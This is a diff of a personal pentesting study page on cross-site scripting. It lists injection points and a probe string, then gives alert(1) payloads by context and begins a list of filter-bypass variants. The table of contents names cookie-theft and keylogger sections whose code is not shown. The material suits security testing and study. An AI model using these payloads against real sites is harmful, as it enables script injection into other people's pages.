@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:47 -->
+<!-- 2026-12-01 Tue 21:31 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Cross-Site Scripting</title>
@@ -868,49 +868,49 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgd5a54cb">1. XSS Types</a></li>
-<li><a href="#org21406f9">2. Finding XSS</a>
+<li><a href="#org78ed1e1">1. XSS Types</a></li>
+<li><a href="#org4c9bb27">2. Finding XSS</a>
 <ul>
-<li><a href="#org95a3451">Injection Points</a></li>
-<li><a href="#orgb28e114">Initial Probe</a></li>
+<li><a href="#org7f54c91">Injection Points</a></li>
+<li><a href="#orgda328cb">Initial Probe</a></li>
 </ul>
 </li>
-<li><a href="#orga81f1b5">3. Payloads by Context</a>
+<li><a href="#orga96c0e5">3. Payloads by Context</a>
 <ul>
-<li><a href="#org0f7e1ee">HTML Body Context</a></li>
-<li><a href="#org2549f31">HTML Attribute Context</a></li>
-<li><a href="#org21f4246">JavaScript String Context</a></li>
-<li><a href="#org5e7efb2">JavaScript Template Literal Context</a></li>
-<li><a href="#org815c20c">URL/href Context</a></li>
+<li><a href="#orgf906880">HTML Body Context</a></li>
+<li><a href="#org6ae4cc2">HTML Attribute Context</a></li>
+<li><a href="#orga8b0ff6">JavaScript String Context</a></li>
+<li><a href="#org07d3652">JavaScript Template Literal Context</a></li>
+<li><a href="#org9d94e98">URL/href Context</a></li>
 </ul>
 </li>
-<li><a href="#org295dd7a">4. Filter Bypass Techniques</a></li>
-<li><a href="#org1de18dc">5. Useful Payloads Beyond alert(1)</a>
+<li><a href="#orgf0cb799">4. Filter Bypass Techniques</a></li>
+<li><a href="#org2e535c8">5. Useful Payloads Beyond alert(1)</a>
 <ul>
-<li><a href="#orge026e2a">Confirm the origin (cleaner proof than alert)</a></li>
-<li><a href="#org085d234">Cookie theft</a></li>
-<li><a href="#org23d68ac">Session token theft (localStorage)</a></li>
-<li><a href="#orgada0c8f">Keylogger</a></li>
-<li><a href="#orgee9010d">Forced request as victim (CSRF via XSS)</a></li>
-<li><a href="#org258040d">Capture and exfiltrate CSRF token</a></li>
+<li><a href="#org093e0da">Confirm the origin (cleaner proof than alert)</a></li>
+<li><a href="#orgd834286">Cookie theft</a></li>
+<li><a href="#org1547db2">Session token theft (localStorage)</a></li>
+<li><a href="#orgc3fc2da">Keylogger</a></li>
+<li><a href="#orgd233a09">Forced request as victim (CSRF via XSS)</a></li>
+<li><a href="#org94ec1f5">Capture and exfiltrate CSRF token</a></li>
 </ul>
 </li>
-<li><a href="#org7c0f14d">6. DOM-Based XSS</a>
+<li><a href="#org6382275">6. DOM-Based XSS</a>
 <ul>
-<li><a href="#org8bef27d">Common Sources (attacker-controlled input)</a></li>
-<li><a href="#org74ed0c8">Common Sinks (dangerous write operations)</a></li>
-<li><a href="#orgefc27e2">Testing DOM XSS</a></li>
+<li><a href="#orga08913f">Common Sources (attacker-controlled input)</a></li>
+<li><a href="#org11a8183">Common Sinks (dangerous write operations)</a></li>
+<li><a href="#org718510a">Testing DOM XSS</a></li>
 </ul>
 </li>
-<li><a href="#org111ed04">7. Blind XSS</a></li>
-<li><a href="#org07197b9">8. Stored vs Reflected — Testing Approach</a>
+<li><a href="#org2024743">7. Blind XSS</a></li>
+<li><a href="#org5a2631e">8. Stored vs Reflected — Testing Approach</a>
 <ul>
-<li><a href="#org1e7e8b1">Reflected</a></li>
-<li><a href="#orgf0534ec">Stored</a></li>
+<li><a href="#org97ca8f9">Reflected</a></li>
+<li><a href="#org399ab33">Stored</a></li>
 </ul>
 </li>
-<li><a href="#orgaf279ec">9. Reporting Template</a></li>
-<li><a href="#orge1209d1">Tips</a></li>
+<li><a href="#org57b539e">9. Reporting Template</a></li>
+<li><a href="#org9f82c56">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -929,9 +929,9 @@ Related: <a href="20260213T071848==csrf--cross-site-request-forgery__cybersecuri
          <a href="20260611T064753--web-application-testing-methodology__cybersecurity_pentesting_technique.html">Web Application Testing Methodology</a>
          <a href="20260614T002010--pt1-vulnerability-classification-cheat-sheet__comparison_cybersecurity_pentesting_reference.html">PT1 Vulnerability Classification Cheat Sheet</a>
 </p>
-<div id="outline-container-orgd5a54cb" class="outline-2">
-<h2 id="orgd5a54cb">1. XSS Types</h2>
-<div class="outline-text-2" id="text-orgd5a54cb">
+<div id="outline-container-org78ed1e1" class="outline-2">
+<h2 id="org78ed1e1">1. XSS Types</h2>
+<div class="outline-text-2" id="text-org78ed1e1">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -977,50 +977,50 @@ Related: <a href="20260213T071848==csrf--cross-site-request-forgery__cybersecuri
 </table>
 </div>
 </div>
-<div id="outline-container-org21406f9" class="outline-2">
-<h2 id="org21406f9">2. Finding XSS</h2>
-<div class="outline-text-2" id="text-org21406f9">
+<div id="outline-container-org4c9bb27" class="outline-2">
+<h2 id="org4c9bb27">2. Finding XSS</h2>
+<div class="outline-text-2" id="text-org4c9bb27">
 </div>
-<div id="outline-container-org95a3451" class="outline-3">
-<h3 id="org95a3451">Injection Points</h3>
-<div class="outline-text-3" id="text-org95a3451">
+<div id="outline-container-org7f54c91" class="outline-3">
+<h3 id="org7f54c91">Injection Points</h3>
+<div class="outline-text-3" id="text-org7f54c91">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_a3b0c6903c0141d781c0b5fec46fc5fe>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_36e22ef262074ff8bcd9bce8c079c438>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a3b0c6903c0141d781c0b5fec46fc5fe=document.querySelector('button[name=btn_a3b0c6903c0141d781c0b5fec46fc5fe]');
-copyBtnbtn_a3b0c6903c0141d781c0b5fec46fc5fe.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`Test every input that appears in the response:\n- URL parameters: ?q=, ?name=, ?search=\n- Form fields: login, search, comment, profile fields\n- HTTP headers reflected in response: User-Agent, Referer, X-Forwarded-For\n- JSON/API response values rendered in the page\n- URL path segments: /user/<name>/profile\n`);copyBtnbtn_a3b0c6903c0141d781c0b5fec46fc5fe.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a3b0c6903c0141d781c0b5fec46fc5fe.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_36e22ef262074ff8bcd9bce8c079c438=document.querySelector('button[name=btn_36e22ef262074ff8bcd9bce8c079c438]');
+copyBtnbtn_36e22ef262074ff8bcd9bce8c079c438.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`Test every input that appears in the response:\n- URL parameters: ?q=, ?name=, ?search=\n- Form fields: login, search, comment, profile fields\n- HTTP headers reflected in response: User-Agent, Referer, X-Forwarded-For\n- JSON/API response values rendered in the page\n- URL path segments: /user/<name>/profile\n`);copyBtnbtn_36e22ef262074ff8bcd9bce8c079c438.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_36e22ef262074ff8bcd9bce8c079c438.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">Test every input that appears in the response:
+<pre class="src src-text"><code>Test every input that appears in the response:
 - URL parameters: ?q=, ?name=, ?search=
 - Form fields: login, search, comment, profile fields
 - HTTP headers reflected in response: User-Agent, Referer, X-Forwarded-For
 - JSON/API response values rendered in the page
 - URL path segments: /user/&lt;name&gt;/profile
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb28e114" class="outline-3">
-<h3 id="orgb28e114">Initial Probe</h3>
-<div class="outline-text-3" id="text-orgb28e114">
+<div id="outline-container-orgda328cb" class="outline-3">
+<h3 id="orgda328cb">Initial Probe</h3>
+<div class="outline-text-3" id="text-orgda328cb">
 <p>
 Start with a benign string that is visually distinct — confirm
 it appears in the response before injecting payloads:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ddbd56e8483a430bb80507c32bf103b3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f8482850e28744daa8879a3f4d6dcea0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ddbd56e8483a430bb80507c32bf103b3=document.querySelector('button[name=btn_ddbd56e8483a430bb80507c32bf103b3]');
-copyBtnbtn_ddbd56e8483a430bb80507c32bf103b3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Probe string — check where it appears in the response\nxsstest1234\n\n# Then check the page source to identify the context:\n# - Between HTML tags: <p>xsstest1234</p>\n# - In an attribute: <input value=\"xsstest1234\">\n# - In a script block: var x = \"xsstest1234\";\n# - In a URL: href=\"xsstest1234\"\n`);copyBtnbtn_ddbd56e8483a430bb80507c32bf103b3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ddbd56e8483a430bb80507c32bf103b3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f8482850e28744daa8879a3f4d6dcea0=document.querySelector('button[name=btn_f8482850e28744daa8879a3f4d6dcea0]');
+copyBtnbtn_f8482850e28744daa8879a3f4d6dcea0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Probe string — check where it appears in the response\nxsstest1234\n\n# Then check the page source to identify the context:\n# - Between HTML tags: <p>xsstest1234</p>\n# - In an attribute: <input value=\"xsstest1234\">\n# - In a script block: var x = \"xsstest1234\";\n# - In a URL: href=\"xsstest1234\"\n`);copyBtnbtn_f8482850e28744daa8879a3f4d6dcea0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f8482850e28744daa8879a3f4d6dcea0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Probe string &#8212; check where it appears in the response
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Probe string &#8212; check where it appears in the response
 </span>xsstest1234
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Then check the page source to identify the context:
@@ -1028,7 +1028,7 @@ let res = copyTextToClipboard(`# Probe string — check where it appears in the 
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">- In an attribute: &lt;input value="xsstest1234"&gt;
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">- In a script block: var x = "xsstest1234";
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">- In a URL: href="xsstest1234"</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1037,124 +1037,124 @@ The context determines which payload to use.
 </div>
 </div>
 </div>
-<div id="outline-container-orga81f1b5" class="outline-2">
-<h2 id="orga81f1b5">3. Payloads by Context</h2>
-<div class="outline-text-2" id="text-orga81f1b5">
+<div id="outline-container-orga96c0e5" class="outline-2">
+<h2 id="orga96c0e5">3. Payloads by Context</h2>
+<div class="outline-text-2" id="text-orga96c0e5">
 </div>
-<div id="outline-container-org0f7e1ee" class="outline-3">
-<h3 id="org0f7e1ee">HTML Body Context</h3>
-<div class="outline-text-3" id="text-org0f7e1ee">
+<div id="outline-container-orgf906880" class="outline-3">
+<h3 id="orgf906880">HTML Body Context</h3>
+<div class="outline-text-3" id="text-orgf906880">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_62cf5bcdef174055b1219c815370e84c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_eb08f2e51dc44e06a0d6b07981908e85>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_62cf5bcdef174055b1219c815370e84c=document.querySelector('button[name=btn_62cf5bcdef174055b1219c815370e84c]');
-copyBtnbtn_62cf5bcdef174055b1219c815370e84c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<script>alert(1)</script>\n<script>alert(document.domain)</script>\n<img src=x onerror=alert(1)>\n<svg onload=alert(1)>\n<body onload=alert(1)>\n<iframe src=\"javascript:alert(1)\">\n`);copyBtnbtn_62cf5bcdef174055b1219c815370e84c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_62cf5bcdef174055b1219c815370e84c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_eb08f2e51dc44e06a0d6b07981908e85=document.querySelector('button[name=btn_eb08f2e51dc44e06a0d6b07981908e85]');
+copyBtnbtn_eb08f2e51dc44e06a0d6b07981908e85.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<script>alert(1)</script>\n<script>alert(document.domain)</script>\n<img src=x onerror=alert(1)>\n<svg onload=alert(1)>\n<body onload=alert(1)>\n<iframe src=\"javascript:alert(1)\">\n`);copyBtnbtn_eb08f2e51dc44e06a0d6b07981908e85.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_eb08f2e51dc44e06a0d6b07981908e85.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-html">&lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;alert(1)&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;
+<pre class="src src-html"><code>&lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;alert(1)&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;alert(document.domain)&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">img</span> src=x onerror=alert(1)&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">svg</span> onload=alert(1)&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">body</span> onload=alert(1)&gt;
 &lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">iframe</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">src</span>=<span style="color: var(--clr-string); background-color: var(--bg-string);">"javascript:alert(1)"</span>&gt;
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org2549f31" class="outline-3">
-<h3 id="org2549f31">HTML Attribute Context</h3>
-<div class="outline-text-3" id="text-org2549f31">
+<div id="outline-container-org6ae4cc2" class="outline-3">
+<h3 id="org6ae4cc2">HTML Attribute Context</h3>
+<div class="outline-text-3" id="text-org6ae4cc2">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_ef507ff3c76246c8b6607582e219edd4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_d14dc8d04a98421db3a349e9159bbd96>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ef507ff3c76246c8b6607582e219edd4=document.querySelector('button[name=btn_ef507ff3c76246c8b6607582e219edd4]');
-copyBtnbtn_ef507ff3c76246c8b6607582e219edd4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!-- Input: <input value=\"INJECT\"> -->\n\" onmouseover=\"alert(1)\n\" autofocus onfocus=\"alert(1)\n\"><script>alert(1)</script>\n\" onclick=\"alert(1)\" \"\n`);copyBtnbtn_ef507ff3c76246c8b6607582e219edd4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ef507ff3c76246c8b6607582e219edd4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d14dc8d04a98421db3a349e9159bbd96=document.querySelector('button[name=btn_d14dc8d04a98421db3a349e9159bbd96]');
+copyBtnbtn_d14dc8d04a98421db3a349e9159bbd96.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!-- Input: <input value=\"INJECT\"> -->\n\" onmouseover=\"alert(1)\n\" autofocus onfocus=\"alert(1)\n\"><script>alert(1)</script>\n\" onclick=\"alert(1)\" \"\n`);copyBtnbtn_d14dc8d04a98421db3a349e9159bbd96.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d14dc8d04a98421db3a349e9159bbd96.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-html"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">&lt;!-- </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: &lt;input value="INJECT"&gt;</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"> --&gt;</span>
+<pre class="src src-html"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">&lt;!-- </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: &lt;input value="INJECT"&gt;</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"> --&gt;</span>
 " <span style="color: var(--clr-variable); background-color: var(--bg-variable);">onmouseover</span>="alert(1)
 " autofocus <span style="color: var(--clr-variable); background-color: var(--bg-variable);">onfocus</span>="alert(1)
 "&gt;&lt;<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;alert(1)&lt;/<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">script</span>&gt;
 " <span style="color: var(--clr-variable); background-color: var(--bg-variable);">onclick</span>="alert(1)" "
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org21f4246" class="outline-3">
-<h3 id="org21f4246">JavaScript String Context</h3>
-<div class="outline-text-3" id="text-org21f4246">
+<div id="outline-container-orga8b0ff6" class="outline-3">
+<h3 id="orga8b0ff6">JavaScript String Context</h3>
+<div class="outline-text-3" id="text-orga8b0ff6">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>JAVASCRIPT</span><button class='copyBtn' name=btn_6f060b7c03f84eb4b4fcce8c2880e762>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>JAVASCRIPT</span><button class='copyBtn' name=btn_c386e0facbc246dca48a1dfe589f3e0a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6f060b7c03f84eb4b4fcce8c2880e762=document.querySelector('button[name=btn_6f060b7c03f84eb4b4fcce8c2880e762]');
-copyBtnbtn_6f060b7c03f84eb4b4fcce8c2880e762.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`// Input: var x = \"INJECT\";\n\"-alert(1)-\"\n\";alert(1)//\n\\\";alert(1)//\n'+alert(1)+'\n`);copyBtnbtn_6f060b7c03f84eb4b4fcce8c2880e762.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6f060b7c03f84eb4b4fcce8c2880e762.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c386e0facbc246dca48a1dfe589f3e0a=document.querySelector('button[name=btn_c386e0facbc246dca48a1dfe589f3e0a]');
+copyBtnbtn_c386e0facbc246dca48a1dfe589f3e0a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`// Input: var x = \"INJECT\";\n\"-alert(1)-\"\n\";alert(1)//\n\\\";alert(1)//\n'+alert(1)+'\n`);copyBtnbtn_c386e0facbc246dca48a1dfe589f3e0a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c386e0facbc246dca48a1dfe589f3e0a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-javascript"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">// </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: var x = "INJECT";
+<pre class="src src-javascript"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">// </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: var x = "INJECT";
 </span><span style="color: var(--clr-string); background-color: var(--bg-string);">"-alert(1)-"</span>
 <span style="color: var(--clr-string); background-color: var(--bg-string);">";alert(1)//
 \";alert(1)//
 '+alert(1)+'</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org5e7efb2" class="outline-3">
-<h3 id="org5e7efb2">JavaScript Template Literal Context</h3>
-<div class="outline-text-3" id="text-org5e7efb2">
+<div id="outline-container-org07d3652" class="outline-3">
+<h3 id="org07d3652">JavaScript Template Literal Context</h3>
+<div class="outline-text-3" id="text-org07d3652">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>JAVASCRIPT</span><button class='copyBtn' name=btn_207bf87cd1f648f2b16922916f321a0b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>JAVASCRIPT</span><button class='copyBtn' name=btn_c2259d94edf545a682193aa42b9e1f00>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_207bf87cd1f648f2b16922916f321a0b=document.querySelector('button[name=btn_207bf87cd1f648f2b16922916f321a0b]');
-copyBtnbtn_207bf87cd1f648f2b16922916f321a0b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`// Input: var x = \`INJECT\`;\n${alert(1)}\n`);copyBtnbtn_207bf87cd1f648f2b16922916f321a0b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_207bf87cd1f648f2b16922916f321a0b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c2259d94edf545a682193aa42b9e1f00=document.querySelector('button[name=btn_c2259d94edf545a682193aa42b9e1f00]');
+copyBtnbtn_c2259d94edf545a682193aa42b9e1f00.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`// Input: var x = \`INJECT\`;\n${alert(1)}\n`);copyBtnbtn_c2259d94edf545a682193aa42b9e1f00.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c2259d94edf545a682193aa42b9e1f00.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-javascript"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">// </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: var x = `INJECT`;
+<pre class="src src-javascript"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">// </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: var x = `INJECT`;
 </span>${alert(1)}
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org815c20c" class="outline-3">
-<h3 id="org815c20c">URL/href Context</h3>
-<div class="outline-text-3" id="text-org815c20c">
+<div id="outline-container-org9d94e98" class="outline-3">
+<h3 id="org9d94e98">URL/href Context</h3>
+<div class="outline-text-3" id="text-org9d94e98">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_2edb2323a7514fd38d41125d116e4b4f>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_add680a947fc440891afdf29edcc5775>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2edb2323a7514fd38d41125d116e4b4f=document.querySelector('button[name=btn_2edb2323a7514fd38d41125d116e4b4f]');
-copyBtnbtn_2edb2323a7514fd38d41125d116e4b4f.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!-- Input: <a href=\"INJECT\"> -->\njavascript:alert(1)\n`);copyBtnbtn_2edb2323a7514fd38d41125d116e4b4f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2edb2323a7514fd38d41125d116e4b4f.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_add680a947fc440891afdf29edcc5775=document.querySelector('button[name=btn_add680a947fc440891afdf29edcc5775]');
+copyBtnbtn_add680a947fc440891afdf29edcc5775.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!-- Input: <a href=\"INJECT\"> -->\njavascript:alert(1)\n`);copyBtnbtn_add680a947fc440891afdf29edcc5775.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_add680a947fc440891afdf29edcc5775.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-html"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">&lt;!-- </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: &lt;a href="INJECT"&gt;</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"> --&gt;</span>
+<pre class="src src-html"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);">&lt;!-- </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Input: &lt;a href="INJECT"&gt;</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"> --&gt;</span>
 javascript:alert(1)
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org295dd7a" class="outline-2">
-<h2 id="org295dd7a">4. Filter Bypass Techniques</h2>
-<div class="outline-text-2" id="text-org295dd7a">
+<div id="outline-container-orgf0cb799" class="outline-2">
+<h2 id="orgf0cb799">4. Filter Bypass Techniques</h2>
+<div class="outline-text-2" id="text-orgf0cb799">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_e846c96d4f95495d9bf46731c69dd5e1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_28737d09cffc448083c05474e085f895>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e846c96d4f95495d9bf46731c69dd5e1=document.querySelector('button[name=btn_e846c96d4f95495d9bf46731c69dd5e1]');
-copyBtnbtn_e846c96d4f95495d9bf46731c69dd5e1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!-- Case variation -->\n<ScRiPt>alert(1)</ScRiPt>\n<SCRIPT>alert(1)</SCRIPT>\n\n<!-- No quotes -->\n<img src=x onerror=alert(1)>\n\n<!-- No parentheses -->\n<img src=x onerror=alert\`1\`>\n\n<!-- HTML entities -->\n<img src=x onerror=&#97;lert(1)>\n<img src=x onerror=&#x61;lert(1)>\n\n<!-- Double encoding -->\n%253Cscript%253Ealert(1)%253C/script%253E\n\n<!-- Whitespace variations -->\n<img src=x    onerror   =   alert(1)>\n<img/src=x/onerror=alert(1)>\n\n<!-- Alternative event handlers -->\n<body onpageshow=alert(1)>\n<input autofocus onfocus=alert(1)>\n<select autofocus onfocus=alert(1)>\n<video src=x onerror=alert(1)>\n<audio src=x onerror=alert(1)>\n\n<!-- Broken tag — some parsers repair it -->\n<scr<script>ipt>alert(1)</scr</script>ipt>\n\n<!-- SVG vectors -->\n<svg><script>alert(1)</script></svg>\n<svg><animate onbegin=alert(1) attributeName=x>\n`);copyBtnbtn_e846c96d4f95495d9bf46731c69dd5e1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e846c96d4f95495d9bf46731c69dd5e1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_28737d09cffc448083c05474e085f895=document.querySelector('button[name=btn_28737d09cffc448083c05474e085f895]');
+copyBtnbtn_28737d09cffc448083c05474e085f895.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!-- Case variation -->\n<ScRiPt>alert(1)</ScRiPt>\n<SCRIPT>alert(1)</SCRIPT>\n\n<!-- No quotes -->\n<img src=x onerror=alert(1)>\n\n<!-- No parentheses -->\n<img src=x onerror=alert\`1\`>\n\n<!-- HTML entities -->\n<img src=x onerror=&#97;lert(1)>\n<img src=x onerror=&#x61;lert(1)>\n\n<!-- Double encoding -->\n%253Cscript%253Ealert(1)%253C/script%253E\n\n<!-- Whitespace variations -->\n<img src=x    onerror   =   alert(1)>\n<img/src=x/onerror=alert(1)>\n\n<!-- Alternative event handlers -->\n<body onpageshow=alert(1)>\n<input autofocus onfocus=alert(1)>\n<select autofocus onfocus=alert(1)>\n<video src=x onerror=alert(1)>\n<audio src=x onerror=alert(1)>\n\n<!-- Broken tag — some parsers repair it -->\n<scr<script>ipt>alert(1)</scr</script>ipt>\n\n<!-- SVG vectors -->\n<svg><script>alert(1)</script></svg>\n<svg><animate onbegin=alert(1) attributeName=x>\n`);copyBtnbtn_28737d09cffc448083c05474e085f895.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_28737d09cffc448083c05474e085f895.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
